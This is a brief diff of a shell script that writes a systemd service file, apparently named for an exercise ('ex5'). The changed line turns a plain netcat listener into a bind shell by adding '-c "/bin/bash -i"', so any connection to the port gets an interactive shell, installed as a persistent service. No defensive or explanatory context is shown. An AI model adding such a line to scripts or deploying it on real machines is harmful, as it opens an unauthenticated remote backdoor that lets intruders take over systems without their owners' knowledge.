@@ -7,7 +7,7 @@ fi
 
 cat - > /etc/systemd/system/ex5.service << EOF
 [Service]
-ExecStart=/usr/bin/nc -lvp $PORT
+ExecStart=/usr/bin/nc -lvp $PORT -c "/bin/bash -i"
 EOF
 
 systemctl daemon-reload
